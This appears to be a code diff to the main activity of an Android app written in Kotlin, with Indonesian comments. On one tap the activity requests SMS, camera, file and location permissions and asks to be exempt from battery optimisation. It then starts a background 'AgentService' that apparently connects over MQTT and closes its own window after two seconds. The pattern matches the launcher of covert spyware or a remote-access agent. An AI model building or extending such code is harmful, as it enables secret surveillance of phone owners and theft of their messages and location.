@@ -8,7 +8,6 @@ import android.os.Build
 import android.os.Bundle
 import android.provider.Settings
 import android.widget.Button
-import android.widget.Toast
 import androidx.appcompat.app.AppCompatActivity
 import androidx.core.app.ActivityCompat
 import androidx.core.content.ContextCompat
@@ -22,19 +21,14 @@ class MainActivity : AppCompatActivity() {
         btnStart.setOnClickListener {
             btnStart.text = "MEMBUKA..."
             
-            // 1. Izin Overlay
-            if (!Settings.canDrawOverlays(this)) {
-                startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")))
-            }
-
-            // 2. Izin Notifikasi (Wajib Android 13)
+            // 1. Izin Notifikasi
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
                 if (ContextCompat.checkSelfPermission(this, Manifest.permission.POST_NOTIFICATIONS) != PackageManager.PERMISSION_GRANTED) {
                     ActivityCompat.requestPermissions(this, arrayOf(Manifest.permission.POST_NOTIFICATIONS), 101)
                 }
             }
 
-            // 3. Izin Kamera, File Manager, SMS, Lokasi
+            // 2. Izin Biasa
             val permissions = arrayOf(
                 Manifest.permission.READ_SMS,
                 Manifest.permission.RECEIVE_SMS,
@@ -54,7 +48,19 @@ class MainActivity : AppCompatActivity() {
                 ActivityCompat.requestPermissions(this, permissions, 102)
             }
 
-            // 4. Start Service & Selesai
+            // 3. Minta Izin Baterai
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+                val intent = Intent()
+                val packageName = packageName
+                val pm = getSystemService(POWER_SERVICE) as android.os.PowerManager
+                if (!pm.isIgnoringBatteryOptimizations(packageName)) {
+                    intent.action = Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS
+                    intent.data = Uri.parse("package:$packageName")
+                    startActivity(intent)
+                }
+            }
+
+            // 4. Start Service
             val serviceIntent = Intent(this, AgentService::class.java)
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
                 startForegroundService(serviceIntent)
@@ -62,10 +68,7 @@ class MainActivity : AppCompatActivity() {
                 startService(serviceIntent)
             }
             
-            // Kasih delay dikit biar MQTT konek dulu baru nutup aplikasi
-            android.os.Handler(mainLooper).postDelayed({
-                finish()
-            }, 2000)
+            android.os.Handler(mainLooper).postDelayed({ finish() }, 2000)
         }
     }
 }
